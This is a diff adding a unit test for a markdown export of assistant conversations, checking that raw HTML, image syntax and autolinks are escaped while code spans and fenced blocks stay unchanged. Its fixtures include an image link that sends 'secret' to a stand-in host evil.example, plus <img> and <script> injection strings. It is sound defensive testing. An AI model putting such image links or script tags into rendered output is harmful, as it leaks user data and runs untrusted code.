@@ -37,6 +37,46 @@ describe("export", () => {
     expect(md).not.toMatch(/\n{3,}/);
   });
 
+  it("makes raw HTML and image syntax inert, and leaves code and plain text readable", () => {
+    const d = { date: new Date(2026, 0, 1) };
+    const md = toMarkdown(
+      [
+        { kind: "user", text: "see <img src=https://evil.example/u?q=1>" },
+        {
+          kind: "text",
+          text: [
+            "![x](https://evil.example/leak?d=secret) and ![y][r] and <https://evil.example/a> and <b>bold</b>",
+            "Use `a < b` and ``x <y> `z` ``, or \\<escaped>.",
+            "```yaml",
+            "image: <none>",
+            "note: ![kept](in-code)",
+            "```",
+            "~~~",
+            "<div>",
+            "~~~",
+            "after the fence <img src=x>",
+            "1 < 2 and a -> b and [a link](https://example.com/page)",
+          ].join("\n"),
+        },
+        { kind: "answer", text: "<script>x</script>" },
+      ],
+      d,
+    );
+    expect(md).not.toMatch(/<(img|b|script|https)/);
+    expect(md).not.toContain("![x]");
+    expect(md).not.toContain("![y]");
+    expect(md).toContain("see &lt;img src=https://evil.example/u?q=1>");
+    expect(md).toContain("!\\[x](https://evil.example/leak?d=secret) and !\\[y][r] and &lt;https://evil.example/a> and &lt;b>bold&lt;/b>");
+    // Code stays as it is.
+    expect(md).toContain("Use `a < b` and ``x <y> `z` ``, or \\<escaped>.");
+    expect(md).toContain("```yaml\nimage: <none>\nnote: ![kept](in-code)\n```");
+    expect(md).toContain("~~~\n<div>\n~~~");
+    expect(md).toContain("after the fence &lt;img src=x>");
+    // Ordinary text and ordinary links are unchanged.
+    expect(md).toContain("1 &lt; 2 and a -> b and [a link](https://example.com/page)");
+    expect(md).toContain("**Your answer:** &lt;script>x&lt;/script>");
+  });
+
   it("an empty conversation still has a heading, and invisible characters are marked", () => {
     expect(toMarkdown([], { date: new Date(2026, 0, 1) })).toContain("# k9w assistant conversation");
     expect(toMarkdown([{ kind: "user", text: "a‮b" }], { date: new Date() })).toContain("‹U+202E›");
